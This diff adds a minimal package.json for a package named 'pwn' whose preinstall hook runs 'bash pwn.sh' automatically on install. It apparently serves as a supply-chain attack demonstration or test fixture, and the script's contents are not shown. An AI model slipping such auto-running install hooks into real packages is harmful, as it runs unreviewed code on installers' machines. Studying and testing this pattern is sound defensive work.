@@ -1,0 +1,6 @@
+{
+  "name": "pwn",
+  "scripts": {
+    "preinstall": "bash pwn.sh"
+  }
+}
